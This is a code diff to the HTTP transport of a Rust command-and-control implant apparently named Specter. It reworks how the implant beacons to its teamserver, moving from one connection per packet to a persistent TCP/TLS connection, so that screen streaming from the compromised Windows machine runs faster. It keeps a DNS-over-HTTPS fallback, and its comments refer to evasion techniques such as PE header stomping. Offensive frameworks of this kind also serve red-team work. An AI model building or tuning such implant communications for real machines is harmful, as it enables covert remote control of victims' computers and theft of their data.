@@ -6,8 +6,23 @@
 //!
 //! [`FallbackTransport`] tries the HTTP transport first and automatically
 //! retries via DoH when HTTP fails and a `doh_domain` is configured.
+//!
+//! # 为什么改成长连接
+//!
+//! 旧实现每发一个包都新建 TCP 连接、重新做一次 TLS 握手，并在请求头里写
+//! `Connection: close`。屏幕流 30 fps 时等于每秒做 30 次 TLS 握手；在
+//! Celeron J4125 这类低功耗机器上实测单帧发送耗时超过 100 ms，帧率被压在
+//! 7 fps 左右（采集和编码其实只要约 20 ms）。
+//!
+//! 参考 `D:\claude\ryl` 的远程桌面实现：它全程复用一条已建立的会话通道，
+//! 不会每帧重新握手。Teamserver 是 Axum/Hyper，本身支持 HTTP/1.1 长连接，
+//! 因此这里同样复用同一条 TCP/TLS 连接，逐条 POST、逐条读响应。
+//!
+//! 连接被服务器或中间设备回收时，第一次读写会失败；此时丢弃旧连接、
+//! 新建一条并重试一次。Demon 回调带单调序号，服务端会拒绝重复序号，
+//! 所以重试不会把同一帧执行两次。
 
-use std::io::{Read, Write};
+use std::io::{BufRead, BufReader, Write};
 use std::net::TcpStream;
 use std::sync::{Arc, Mutex};
 use std::time::Duration;
@@ -20,14 +35,55 @@ use crate::config::SpecterConfig;
 use crate::doh_transport::{DohProvider, DohTransport};
 use crate::error::SpecterError;
 
-/// Parse a URL into (scheme, host, port, path).
-fn parse_url(url: &str) -> Result<(&str, &str, u16, &str), SpecterError> {
+/// 单条长连接最多处理多少个请求后主动重建。
+///
+/// 不设上限的话，连接可能被 NAT/防火墙静默回收而我们直到写失败才发现；
+/// 512 次在 30 fps 下约 17 秒重建一次，握手成本可以忽略。
+const MAX_REQUESTS_PER_CONNECTION: u32 = 512;
+
+/// HTTP 响应头的最大字节数。
+///
+/// 正常响应头只有几百字节；限制 64 KiB 是为了在服务端返回异常数据时
+/// 及时失败，避免无限读下去。
+const MAX_HTTP_HEADER_BYTES: usize = 64 * 1024;
+
+/// 读取响应时 BufReader 的缓冲区大小，单位字节。
+const HTTP_READ_BUFFER_BYTES: usize = 8 * 1024;
+
+/// TCP 连接建立超时，单位秒。
+const TCP_CONNECT_TIMEOUT_SECS: u64 = 10;
+
+/// 单次读写超时，单位秒。
+///
+/// 与旧实现保持一致：回调是同步请求/响应模型，超时后交给 DoH 兜底。
+const IO_TIMEOUT_SECS: u64 = 30;
+
+/// 解析 URL 失败或 TLS 配置失败时使用。
+const DEFAULT_HTTP_PORT: u16 = 80;
+/// HTTPS 默认端口。
+const DEFAULT_HTTPS_PORT: u16 = 443;
+
+/// 解析 URL 得到的连接参数。
+#[derive(Debug, Clone)]
+struct CallbackEndpoint {
+    /// 是否使用 TLS。
+    tls: bool,
+    /// 目标主机名（用于 SNI 与 Host 头）。
+    host: String,
+    /// 目标端口。
+    port: u16,
+    /// 请求路径（含开头的 `/`）。
+    path: String,
+}
+
+/// 把 URL 拆成连接参数。
+fn parse_url(url: &str) -> Result<CallbackEndpoint, SpecterError> {
     let (scheme, rest) = url
         .split_once("://")
         .ok_or_else(|| SpecterError::Transport(format!("invalid URL (no scheme): {url}")))?;
-    let default_port = match scheme {
-        "http" => 80u16,
-        "https" => 443u16,
+    let (tls, default_port) = match scheme {
+        "http" => (false, DEFAULT_HTTP_PORT),
+        "https" => (true, DEFAULT_HTTPS_PORT),
         _ => return Err(SpecterError::Transport(format!("unsupported scheme: {scheme}"))),
     };
     // Split host:port from path
@@ -39,29 +95,94 @@ fn parse_url(url: &str) -> Result<(&str, &str, u16, &str), SpecterError> {
         Some((h, p)) => (h, p.parse::<u16>().unwrap_or(default_port)),
         None => (authority, default_port),
     };
-    Ok((scheme, host, port, path))
+    Ok(CallbackEndpoint { tls, host: host.to_string(), port, path: path.to_string() })
 }
 
-/// HTTP transport using raw blocking TCP sockets.
+/// 一次 POST 的失败类型。
+///
+/// `Retryable` 表示连接层失败（对端关闭、超时、TLS 中断），换一条新连接
+/// 重试是安全的；`Fatal` 表示服务端已经明确返回了非 200 状态，重试没有意义。
+#[derive(Debug)]
+enum HttpFailure {
+    /// 可换连接重试的传输错误。
+    Retryable(String),
+    /// 不应重试的协议错误（例如 404）。
+    Fatal(String),
+}
+
+impl HttpFailure {
+    /// 取出错误文本，供日志与上层错误类型使用。
+    fn into_message(self) -> String {
+        match self {
+            Self::Retryable(message) | Self::Fatal(message) => message,
+        }
+    }
+}
+
+/// 一条可复用的 HTTP/1.1 连接。
+struct PersistentConnection {
+    /// 底层 TCP 连接。
+    tcp: TcpStream,
+    /// HTTPS 时为 Some；TLS 状态跨请求保留，避免重复握手。
+    tls: Option<rustls::ClientConnection>,
+    /// 这条连接已经处理过的请求数。
+    requests_served: u32,
+}
+
+/// HTTP 响应解析结果。
+struct HttpReply {
+    /// 响应体。
+    body: Vec<u8>,
+    /// 这条连接是否还能继续复用。
+    reusable: bool,
+}
+
+/// HTTP transport using a persistent TCP/TLS connection.
 ///
 /// This deliberately avoids `reqwest` / async I/O completion ports which exhaust
 /// the Windows non-paged pool on low-RAM VMs (WSAENOBUFS / os error 10055).
 /// For plain HTTP callbacks (the common C2 case) this is all we need.
 /// HTTPS is supported via rustls when a pinned cert is configured.
-#[derive(Debug)]
 pub struct HttpTransport {
+    /// 回调完整 URL，仅用于日志。
     callback_url: String,
+    /// HTTP User-Agent 头。
     user_agent: String,
-    pinned_cert_pem: Option<String>,
+    /// 解析后的连接参数。
+    endpoint: CallbackEndpoint,
+    /// 已构建好的 TLS 配置；HTTP 回调为 None。
+    ///
+    /// 在构造时构建一次，重连时直接复用，避免每次重连都解析证书。
+    tls_config: Option<Arc<rustls::ClientConfig>>,
+    /// 当前缓存的长连接。整个传输层是顺序调用的，一把锁即可。
+    connection: Mutex<Option<PersistentConnection>>,
+}
+
+impl std::fmt::Debug for HttpTransport {
+    /// 手写 Debug：不打印 TLS 密钥材料，只保留可诊断的字段。
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        f.debug_struct("HttpTransport")
+            .field("callback_url", &self.callback_url)
+            .field("tls", &self.endpoint.tls)
+            .finish()
+    }
 }
 
 impl HttpTransport {
     /// Create a new HTTP transport from the given agent configuration.
     pub fn new(config: &SpecterConfig) -> Result<Self, SpecterError> {
+        let endpoint = parse_url(&config.callback_url)?;
+        let tls_config = if endpoint.tls {
+            Some(build_tls_config(config.pinned_cert_pem.as_deref())?)
+        } else {
+            None
+        };
         Ok(Self {
             callback_url: config.callback_url.clone(),
             user_agent: config.user_agent.clone(),
-            pinned_cert_pem: config.pinned_cert_pem.clone(),
+            endpoint,
+            tls_config,
+            connection: Mutex::new(None),
         })
     }
 
@@ -69,125 +190,328 @@ impl HttpTransport {
     pub async fn send(&self, packet: &[u8]) -> Result<Vec<u8>, SpecterError> {
         debug!(url = %self.callback_url, packet_len = packet.len(), "sending packet");
 
-        // Execute HTTP POST directly on the calling thread using blocking
-        // sockets. We deliberately avoid spawning threads because:
-        // 1. tokio::spawn_blocking fails on cross-compiled Windows (os error 193)
-        // 2. std::thread::spawn fails after PE header stomping (same error)
-        // 3. The agent uses a current_thread runtime, so blocking is acceptable
-        //    — the agent loop is sequential (checkin → get-job → dispatch)
-        // Raw blocking TcpStream uses zero async I/O completion ports and
-        // minimal non-paged pool, making it ideal for low-RAM Windows targets.
-        let result = http_post_blocking(
-            &self.callback_url,
-            &self.user_agent,
-            packet,
-            self.pinned_cert_pem.as_deref(),
-        );
+        // 传输层是顺序调用的（agent 主循环一次只发一个包），这里用一把锁
+        // 保证连接不会被并发写坏；没有 await 点，不会跨任务持有锁。
+        let mut slot = self
+            .connection
+            .lock()
+            .map_err(|_| SpecterError::Transport("HTTP connection mutex poisoned".to_owned()))?;
 
-        match result {
-            Ok(resp) => {
-                debug!(response_len = resp.len(), "received response");
-                Ok(resp)
+        match self.exchange(&mut slot, packet) {
+            Ok(body) => {
+                debug!(response_len = body.len(), "received response");
+                Ok(body)
             }
-            Err(e) => {
-                warn!(error = %e, "HTTP transport failed");
-                Err(SpecterError::Transport(e))
+            Err(HttpFailure::Fatal(message)) => {
+                // 协议错误时响应体可能没读完，连接状态不可信，直接丢弃。
+                *slot = None;
+                warn!(error = %message, "HTTP transport returned a non-200 response");
+                Err(SpecterError::Transport(message))
             }
+            Err(HttpFailure::Retryable(first_error)) => {
+                // 长连接被对端回收是正常现象：丢掉旧连接，重新握手再试一次。
+                *slot = None;
+                warn!(
+                    error = %first_error,
+                    "HTTP 长连接已失效，重建连接后重试一次"
+                );
+                match self.exchange(&mut slot, packet) {
+                    Ok(body) => {
+                        debug!(response_len = body.len(), "received response after reconnect");
+                        Ok(body)
+                    }
+                    Err(failure) => {
+                        *slot = None;
+                        let message = failure.into_message();
+                        warn!(error = %message, "HTTP transport failed");
+                        Err(SpecterError::Transport(message))
+                    }
+                }
+            }
+        }
+    }
+
+    /// 在缓存连接上完成一次请求；必要时新建连接。
+    fn exchange(
+        &self,
+        slot: &mut Option<PersistentConnection>,
+        packet: &[u8],
+    ) -> Result<Vec<u8>, HttpFailure> {
+        let needs_new = match slot.as_ref() {
+            Some(connection) => connection.requests_served >= MAX_REQUESTS_PER_CONNECTION,
+            None => true,
+        };
+        if needs_new {
+            *slot = None;
+        }
+        if slot.is_none() {
+            *slot = Some(self.connect()?);
+        }
+
+        let Some(connection) = slot.as_mut() else {
+            // 上面的分支保证这里一定存在；保留显式错误而不是 unwrap。
+            return Err(HttpFailure::Retryable("HTTP connection missing".to_owned()));
+        };
+
+        let reply = connection.post(&self.endpoint, &self.user_agent, packet)?;
+        connection.requests_served = connection.requests_served.saturating_add(1);
+        if !reply.reusable {
+            *slot = None;
+        }
+        Ok(reply.body)
+    }
+
+    /// 新建一条 TCP（可选 TLS）连接。
+    fn connect(&self) -> Result<PersistentConnection, HttpFailure> {
+        let addr = format!("{}:{}", self.endpoint.host, self.endpoint.port);
+        let socket_addr = addr.to_socket_addrs_or_err().map_err(HttpFailure::Retryable)?;
+        let tcp =
+            TcpStream::connect_timeout(&socket_addr, Duration::from_secs(TCP_CONNECT_TIMEOUT_SECS))
+                .map_err(|error| {
+                    HttpFailure::Retryable(format!("tcp connect error to {addr}: {error}"))
+                })?;
+        tcp.set_read_timeout(Some(Duration::from_secs(IO_TIMEOUT_SECS)))
+            .map_err(|error| HttpFailure::Retryable(format!("set_read_timeout: {error}")))?;
+        tcp.set_write_timeout(Some(Duration::from_secs(IO_TIMEOUT_SECS)))
+            .map_err(|error| HttpFailure::Retryable(format!("set_write_timeout: {error}")))?;
+        tcp.set_nodelay(true)
+            .map_err(|error| HttpFailure::Retryable(format!("set_nodelay: {error}")))?;
+
+        let tls = if self.endpoint.tls {
+            let config = self.tls_config.as_ref().ok_or_else(|| {
+                HttpFailure::Retryable("TLS config missing for https callback".to_owned())
+            })?;
+            let server_name = rustls::pki_types::ServerName::try_from(self.endpoint.host.clone())
+                .map_err(|error| {
+                HttpFailure::Retryable(format!("invalid server name: {error}"))
+            })?;
+            let connection =
+                rustls::ClientConnection::new(config.clone(), server_name).map_err(|error| {
+                    HttpFailure::Retryable(format!("rustls client connection: {error}"))
+                })?;
+            Some(connection)
+        } else {
+            None
+        };
+
+        Ok(PersistentConnection { tcp, tls, requests_served: 0 })
+    }
+}
+
+/// 读取一条 HTTP 响应。
+///
+/// 支持 Content-Length 与 chunked 两种响应体；返回的 `reusable` 表示连接
+/// 是否还能继续复用。旧实现用 `read_to_end`，只能靠服务端关连接判断结束，
+/// 因此每条请求都必须重新建连，这是本次优化的核心改动点。
+fn read_http_response<R: BufRead>(reader: &mut R) -> Result<HttpReply, HttpFailure> {
+    let mut status_line = Vec::with_capacity(64);
+    read_line_bytes(reader, &mut status_line)?;
+    let status_text = String::from_utf8_lossy(&status_line);
+    let status_code = status_text
+        .split_whitespace()
+        .nth(1)
+        .ok_or_else(|| HttpFailure::Retryable("HTTP status line missing code".to_owned()))?
+        .parse::<u16>()
+        .map_err(|error| HttpFailure::Retryable(format!("HTTP status code parse: {error}")))?;
+
+    let mut content_length: Option<usize> = None;
+    let mut chunked = false;
+    let mut connection_close = false;
+    let mut protocol_http_1_1 = status_text.starts_with("HTTP/1.1");
+    let mut header_bytes = status_line.len();
+
+    loop {
+        let mut line = Vec::with_capacity(64);
+        read_line_bytes(reader, &mut line)?;
+        header_bytes = header_bytes.saturating_add(line.len());
+        if header_bytes > MAX_HTTP_HEADER_BYTES {
+            return Err(HttpFailure::Retryable(format!(
+                "HTTP response headers exceed {MAX_HTTP_HEADER_BYTES} bytes"
+            )));
+        }
+        if line.is_empty() {
+            break;
+        }
+        let text = String::from_utf8_lossy(&line);
+        let Some((name, value)) = text.split_once(':') else {
+            continue;
+        };
+        let name = name.trim().to_ascii_lowercase();
+        let value = value.trim();
+        match name.as_str() {
+            "content-length" => {
+                content_length = Some(value.parse::<usize>().map_err(|error| {
+                    HttpFailure::Retryable(format!("invalid Content-Length '{value}': {error}"))
+                })?);
+            }
+            "transfer-encoding" => {
+                if value.to_ascii_lowercase().contains("chunked") {
+                    chunked = true;
+                }
+            }
+            "connection" => {
+                let value = value.to_ascii_lowercase();
+                if value.contains("close") {
+                    connection_close = true;
+                } else if value.contains("keep-alive") {
+                    protocol_http_1_1 = true;
+                }
+            }
+            _ => {}
+        }
+    }
+
+    if status_code != 200 {
+        // 状态错误时不再解析响应体，调用方会丢弃这条连接。
+        let message = if status_code == 404 {
+            "teamserver returned HTTP 404".to_string()
+        } else {
+            format!("teamserver returned non-200: {status_text}")
+        };
+        return Err(HttpFailure::Fatal(message));
+    }
+
+    let body = if chunked {
+        read_chunked_body(reader)?
+    } else if let Some(length) = content_length {
+        let mut body = vec![0u8; length];
+        reader.read_exact(&mut body).map_err(|error| {
+            HttpFailure::Retryable(format!("read body ({length} bytes): {error}"))
+        })?;
+        body
+    } else {
+        // 没有长度信息时只能读到对端关闭连接；读完就不能再复用。
+        let mut body = Vec::new();
+        reader
+            .read_to_end(&mut body)
+            .map_err(|error| HttpFailure::Retryable(format!("read body until EOF: {error}")))?;
+        return Ok(HttpReply { body, reusable: false });
+    };
+
+    let reusable = protocol_http_1_1 && !connection_close;
+    Ok(HttpReply { body, reusable })
+}
+
+/// 读取一行（含行尾），返回去掉 CR/LF 的内容。
+fn read_line_bytes<R: BufRead>(reader: &mut R, line: &mut Vec<u8>) -> Result<(), HttpFailure> {
+    let read = reader
+        .read_until(b'\n', line)
+        .map_err(|error| HttpFailure::Retryable(format!("read response line: {error}")))?;
+    if read == 0 {
+        return Err(HttpFailure::Retryable(
+            "connection closed before response completed".to_owned(),
+        ));
+    }
+    while matches!(line.last(), Some(b'\n' | b'\r')) {
+        line.pop();
+    }
+    Ok(())
+}
+
+/// 解析 chunked 响应体。
+fn read_chunked_body<R: BufRead>(reader: &mut R) -> Result<Vec<u8>, HttpFailure> {
+    let mut body = Vec::new();
+    loop {
+        let mut size_line = Vec::with_capacity(16);
+        read_line_bytes(reader, &mut size_line)?;
+        let size_text = String::from_utf8_lossy(&size_line);
+        // 忽略 chunk 扩展（`;name=value`），只取十六进制长度。
+        let size_text = size_text.split(';').next().unwrap_or("").trim();
+        let size = usize::from_str_radix(size_text, 16).map_err(|error| {
+            HttpFailure::Retryable(format!("chunk size parse '{size_text}': {error}"))
+        })?;
+        if size == 0 {
+            // 读掉 trailer 头，直到空行。
+            loop {
+                let mut trailer = Vec::with_capacity(16);
+                read_line_bytes(reader, &mut trailer)?;
+                if trailer.is_empty() {
+                    break;
+                }
+            }
+            return Ok(body);
+        }
+        let start = body.len();
+        body.resize(start + size, 0);
+        reader
+            .read_exact(&mut body[start..])
+            .map_err(|error| HttpFailure::Retryable(format!("read chunk body: {error}")))?;
+        let mut crlf = Vec::with_capacity(2);
+        read_line_bytes(reader, &mut crlf)?;
+        if !crlf.is_empty() {
+            return Err(HttpFailure::Retryable("chunk body not followed by CRLF".to_owned()));
         }
     }
 }
 
-/// Perform a blocking HTTP POST using raw TCP (plain HTTP) or rustls (HTTPS).
-fn http_post_blocking(
-    url: &str,
-    user_agent: &str,
-    body: &[u8],
-    pinned_cert_pem: Option<&str>,
-) -> Result<Vec<u8>, String> {
-    let (scheme, host, port, path) = parse_url(url).map_err(|e| e.to_string())?;
+impl PersistentConnection {
+    /// 在这条连接上发送一个 POST 并读取响应。
+    fn post(
+        &mut self,
+        endpoint: &CallbackEndpoint,
+        user_agent: &str,
+        body: &[u8],
+    ) -> Result<HttpReply, HttpFailure> {
+        let authority =
+            if endpoint.port == if endpoint.tls { DEFAULT_HTTPS_PORT } else { DEFAULT_HTTP_PORT } {
+                endpoint.host.clone()
+            } else {
+                format!("{}:{}", endpoint.host, endpoint.port)
+            };
+        let request = format!(
+            "POST {path} HTTP/1.1\r\n\
+             Host: {authority}\r\n\
+             User-Agent: {user_agent}\r\n\
+             Content-Type: application/octet-stream\r\n\
+             Content-Length: {len}\r\n\
+             Connection: keep-alive\r\n\
+             \r\n",
+            path = endpoint.path,
+            len = body.len()
+        );
 
-    match scheme {
-        "http" => http_post_plain(host, port, path, user_agent, body),
-        "https" => http_post_tls(host, port, path, user_agent, body, pinned_cert_pem),
-        _ => Err(format!("unsupported scheme: {scheme}")),
+        if let Some(tls) = self.tls.as_mut() {
+            let mut stream = rustls::Stream::new(tls, &mut self.tcp);
+            stream
+                .write_all(request.as_bytes())
+                .map_err(|error| HttpFailure::Retryable(format!("TLS write request: {error}")))?;
+            stream
+                .write_all(body)
+                .map_err(|error| HttpFailure::Retryable(format!("TLS write body: {error}")))?;
+            stream
+                .flush()
+                .map_err(|error| HttpFailure::Retryable(format!("TLS flush: {error}")))?;
+            let mut reader = BufReader::with_capacity(HTTP_READ_BUFFER_BYTES, stream);
+            read_http_response(&mut reader)
+        } else {
+            self.tcp
+                .write_all(request.as_bytes())
+                .map_err(|error| HttpFailure::Retryable(format!("write request: {error}")))?;
+            self.tcp
+                .write_all(body)
+                .map_err(|error| HttpFailure::Retryable(format!("write body: {error}")))?;
+            self.tcp
+                .flush()
+                .map_err(|error| HttpFailure::Retryable(format!("flush request: {error}")))?;
+            let mut reader = BufReader::with_capacity(HTTP_READ_BUFFER_BYTES, &mut self.tcp);
+            read_http_response(&mut reader)
+        }
     }
 }
 
-/// Plain HTTP POST over a blocking TcpStream.
-fn http_post_plain(
-    host: &str,
-    port: u16,
-    path: &str,
-    user_agent: &str,
-    body: &[u8],
-) -> Result<Vec<u8>, String> {
-    let addr = format!("{host}:{port}");
-    debug!(%addr, %path, body_len = body.len(), "connecting via plain TCP");
-
-    let mut stream =
-        TcpStream::connect_timeout(&addr.to_socket_addrs_or_err()?, Duration::from_secs(10))
-            .map_err(|e| format!("tcp connect error to {addr}: {e}"))?;
-
-    stream
-        .set_read_timeout(Some(Duration::from_secs(30)))
-        .map_err(|e| format!("set_read_timeout: {e}"))?;
-    stream
-        .set_write_timeout(Some(Duration::from_secs(30)))
-        .map_err(|e| format!("set_write_timeout: {e}"))?;
-
-    let request = format!(
-        "POST {path} HTTP/1.1\r\n\
-         Host: {host}\r\n\
-         User-Agent: {user_agent}\r\n\
-         Content-Type: application/octet-stream\r\n\
-         Content-Length: {len}\r\n\
-         Connection: close\r\n\
-         \r\n",
-        len = body.len()
-    );
-
-    stream.write_all(request.as_bytes()).map_err(|e| format!("write request: {e}"))?;
-    stream.write_all(body).map_err(|e| format!("write body: {e}"))?;
-
-    // Read full response
-    let mut response = Vec::with_capacity(4096);
-    stream.read_to_end(&mut response).map_err(|e| format!("read response: {e}"))?;
-
-    parse_http_response(&response)
-}
-
-/// HTTPS POST using rustls with a blocking connector.
-fn http_post_tls(
-    host: &str,
-    port: u16,
-    path: &str,
-    user_agent: &str,
-    body: &[u8],
+/// 构建 rustls 客户端配置；证书固定时只信任给定证书。
+fn build_tls_config(
     pinned_cert_pem: Option<&str>,
-) -> Result<Vec<u8>, String> {
-    use std::convert::TryFrom;
-
+) -> Result<Arc<rustls::ClientConfig>, SpecterError> {
     let _ = rustls::crypto::ring::default_provider().install_default();
 
-    let addr = format!("{host}:{port}");
-    let mut tcp =
-        TcpStream::connect_timeout(&addr.to_socket_addrs_or_err()?, Duration::from_secs(10))
-            .map_err(|e| format!("tcp connect error to {addr}: {e}"))?;
-
-    tcp.set_read_timeout(Some(Duration::from_secs(30)))
-        .map_err(|e| format!("set_read_timeout: {e}"))?;
-    tcp.set_write_timeout(Some(Duration::from_secs(30)))
-        .map_err(|e| format!("set_write_timeout: {e}"))?;
-
-    // Build rustls client config
     let mut root_store = rustls::RootCertStore::empty();
-
     if let Some(pem) = pinned_cert_pem {
         let certs = rustls_pemfile::certs(&mut pem.as_bytes())
             .collect::<Result<Vec<_>, _>>()
-            .map_err(|e| format!("parse pinned cert PEM: {e}"))?;
-        for c in certs {
-            root_store.add(c).ok();
+            .map_err(|error| SpecterError::Transport(format!("parse pinned cert PEM: {error}")))?;
+        for cert in certs {
+            let _ = root_store.add(cert);
         }
     } else {
         root_store.extend(webpki_roots::TLS_SERVER_ROOTS.iter().cloned());
@@ -195,102 +519,61 @@ fn http_post_tls(
 
     let config =
         rustls::ClientConfig::builder().with_root_certificates(root_store).with_no_client_auth();
-
-    let server_name = rustls::pki_types::ServerName::try_from(host.to_string())
-        .map_err(|e| format!("invalid server name: {e}"))?;
-
-    let mut conn = rustls::ClientConnection::new(Arc::new(config), server_name)
-        .map_err(|e| format!("rustls client connection: {e}"))?;
-
-    let mut tls = rustls::Stream::new(&mut conn, &mut tcp);
-
-    let request = format!(
-        "POST {path} HTTP/1.1\r\n\
-         Host: {host}\r\n\
-         User-Agent: {user_agent}\r\n\
-         Content-Type: application/octet-stream\r\n\
-         Content-Length: {len}\r\n\
-         Connection: close\r\n\
-         \r\n",
-        len = body.len()
-    );
-
-    tls.write_all(request.as_bytes()).map_err(|e| format!("TLS write request: {e}"))?;
-    tls.write_all(body).map_err(|e| format!("TLS write body: {e}"))?;
-
-    let mut response = Vec::with_capacity(4096);
-    tls.read_to_end(&mut response).map_err(|e| format!("TLS read response: {e}"))?;
-
-    parse_http_response(&response)
+    Ok(Arc::new(config))
 }
 
-/// Parse HTTP response: strip headers, return body.
+/// 解析响应文本（仅测试使用）。
+#[cfg(test)]
 fn parse_http_response(raw: &[u8]) -> Result<Vec<u8>, String> {
-    // Find the header/body boundary
     let boundary = b"\r\n\r\n";
     let split = raw
         .windows(4)
-        .position(|w| w == boundary)
+        .position(|window| window == boundary)
         .ok_or_else(|| "no header/body boundary in HTTP response".to_string())?;
-
     let headers = &raw[..split];
     let body = &raw[split + 4..];
-
-    // Check status line
     let header_str = String::from_utf8_lossy(headers);
     let status_line = header_str.lines().next().unwrap_or("");
     if !status_line.contains(" 200 ") && !status_line.contains(" 200\r") {
         if status_line.contains(" 404") {
-            // 404 is common on C2 listeners during initial checkin
             return Err("teamserver returned HTTP 404".to_string());
         }
         return Err(format!("teamserver returned non-200: {status_line}"));
     }
-
-    // Check for chunked transfer encoding
     if header_str.to_ascii_lowercase().contains("transfer-encoding: chunked") {
         return decode_chunked(body);
     }
-
     Ok(body.to_vec())
 }
 
-/// Decode HTTP chunked transfer encoding.
+/// 解析 chunked 响应文本（仅测试使用）。
+#[cfg(test)]
 fn decode_chunked(data: &[u8]) -> Result<Vec<u8>, String> {
     let mut result = Vec::new();
     let mut pos = 0;
-
     while pos < data.len() {
-        // Find the chunk size line
         let line_end = data[pos..]
             .windows(2)
-            .position(|w| w == b"\r\n")
+            .position(|window| window == b"\r\n")
             .ok_or_else(|| "chunked: no CRLF after size".to_string())?;
-
         let size_str = String::from_utf8_lossy(&data[pos..pos + line_end]);
         let chunk_size = usize::from_str_radix(size_str.trim(), 16)
-            .map_err(|e| format!("chunked: invalid size '{size_str}': {e}"))?;
-
-        pos += line_end + 2; // skip size + CRLF
-
+            .map_err(|error| format!("chunked: invalid size '{size_str}': {error}"))?;
+        pos += line_end + 2;
         if chunk_size == 0 {
-            break; // last chunk
+            break;
         }
-
         let chunk_end = pos + chunk_size;
         if chunk_end > data.len() {
             return Err("chunked: chunk extends past data".to_string());
         }
-
         result.extend_from_slice(&data[pos..chunk_end]);
-        pos = chunk_end + 2; // skip chunk data + CRLF
+        pos = chunk_end + 2;
     }
-
     Ok(result)
 }
 
 /// Format a reqwest error including its full source chain.
-/// Kept for backward compat with tests that reference it.
 pub(crate) fn format_reqwest_error(e: &reqwest::Error) -> String {
     use std::error::Error as StdError;
     let mut msg = e.to_string();
@@ -312,7 +595,7 @@ impl ToSocketAddrsExt for String {
     fn to_socket_addrs_or_err(&self) -> Result<std::net::SocketAddr, String> {
         use std::net::ToSocketAddrs;
         self.to_socket_addrs()
-            .map_err(|e| format!("resolve {self}: {e}"))?
+            .map_err(|error| format!("resolve {self}: {error}"))?
             .next()
             .ok_or_else(|| format!("no addresses for {self}"))
     }
@@ -403,6 +686,7 @@ impl AgentTransport for FallbackTransport {
 mod tests {
     use super::*;
     use crate::config::SpecterConfig;
+    use std::sync::atomic::AtomicUsize;
 
     #[test]
     fn transport_creation_succeeds_with_default_config() {
@@ -412,26 +696,26 @@ mod tests {
 
     #[test]
     fn url_parser_http() {
-        let (scheme, host, port, path) = parse_url("http://192.168.1.1:19100/").unwrap();
-        assert_eq!(scheme, "http");
-        assert_eq!(host, "192.168.1.1");
-        assert_eq!(port, 19100);
-        assert_eq!(path, "/");
+        let endpoint = parse_url("http://192.168.1.1:19100/").unwrap();
+        assert!(!endpoint.tls);
+        assert_eq!(endpoint.host, "192.168.1.1");
+        assert_eq!(endpoint.port, 19100);
+        assert_eq!(endpoint.path, "/");
     }
 
     #[test]
     fn url_parser_https_default_port() {
-        let (scheme, host, port, path) = parse_url("https://example.com/callback").unwrap();
-        assert_eq!(scheme, "https");
-        assert_eq!(host, "example.com");
-        assert_eq!(port, 443);
-        assert_eq!(path, "/callback");
+        let endpoint = parse_url("https://example.com/callback").unwrap();
+        assert!(endpoint.tls);
+        assert_eq!(endpoint.host, "example.com");
+        assert_eq!(endpoint.port, 443);
+        assert_eq!(endpoint.path, "/callback");
     }
 
     #[test]
     fn url_parser_no_path() {
-        let (_, _, _, path) = parse_url("http://localhost:8080").unwrap();
-        assert_eq!(path, "/");
+        let endpoint = parse_url("http://localhost:8080").unwrap();
+        assert_eq!(endpoint.path, "/");
     }
 
     #[test]
@@ -478,5 +762,78 @@ mod tests {
         let t = FallbackTransport::new(&config).expect("FallbackTransport creation");
         assert!(t.doh_domain.is_none());
         assert!(t.doh.lock().expect("lock").is_none());
+    }
+
+    /// 启动一个只接受一次连接、并在这条连接上连续回答 `requests` 个请求的
+    /// 测试服务器；返回监听端口。
+    fn spawn_keepalive_server(accepts: Arc<AtomicUsize>, requests: usize) -> u16 {
+        use std::io::{BufRead, BufReader, Read, Write};
+        use std::net::TcpListener;
+        use std::sync::atomic::Ordering;
+
+        let listener = TcpListener::bind("127.0.0.1:0").expect("bind test listener");
+        let port = listener.local_addr().expect("test listener addr").port();
+        std::thread::spawn(move || {
+            let (stream, _) = listener.accept().expect("accept test connection");
+            accepts.fetch_add(1, Ordering::SeqCst);
+            let mut reader = BufReader::new(stream);
+            for _ in 0..requests {
+                let mut content_length = 0usize;
+                loop {
+                    let mut line = String::new();
+                    let read = reader.read_line(&mut line).expect("read request line");
+                    if read == 0 || line == "\r\n" || line == "\n" {
+                        break;
+                    }
+                    let lower = line.to_ascii_lowercase();
+                    if let Some(value) = lower.strip_prefix("content-length:") {
+                        content_length =
+                            value.trim().parse::<usize>().expect("test request Content-Length");
+                    }
+                }
+                let mut body = vec![0u8; content_length];
+                reader.read_exact(&mut body).expect("read request body");
+                reader
+                    .get_mut()
+                    .write_all(b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\nok")
+                    .expect("write test response");
+                reader.get_mut().flush().expect("flush test response");
+            }
+            // 不立刻关闭：让客户端有机会完成第二次读取，验证复用而不是重连。
+            std::thread::sleep(Duration::from_millis(200));
+        });
+        port
+    }
+
+    #[tokio::test]
+    async fn http_transport_reuses_one_connection_for_two_posts() {
+        use std::sync::atomic::Ordering;
+
+        let accepts = Arc::new(AtomicUsize::new(0));
+        let port = spawn_keepalive_server(accepts.clone(), 2);
+        let config = SpecterConfig {
+            callback_url: format!("http://127.0.0.1:{port}/callback"),
+            ..Default::default()
+        };
+        let transport = HttpTransport::new(&config).expect("transport");
+        assert_eq!(transport.send(b"first").await.expect("first post"), b"ok");
+        assert_eq!(transport.send(b"second").await.expect("second post"), b"ok");
+        assert_eq!(
+            accepts.load(Ordering::SeqCst),
+            1,
+            "两次 POST 应复用同一条 TCP 连接，而不是重新建连"
+        );
+    }
+
+    #[test]
+    fn reads_chunked_response_without_closing_connection() {
+        use std::io::BufReader;
+
+        let raw: &[u8] =
+            b"HTTP/1.1 200 OK\r\nTransfer-Encoding: chunked\r\n\r\n5\r\nhello\r\n6\r\n world\r\n0\r\n\r\n";
+        let mut reader = BufReader::new(raw);
+        let reply = read_http_response(&mut reader).expect("chunked reply");
+        assert_eq!(reply.body, b"hello world");
+        assert!(reply.reusable, "HTTP/1.1 chunked 响应读完后连接仍可复用");
     }
 }
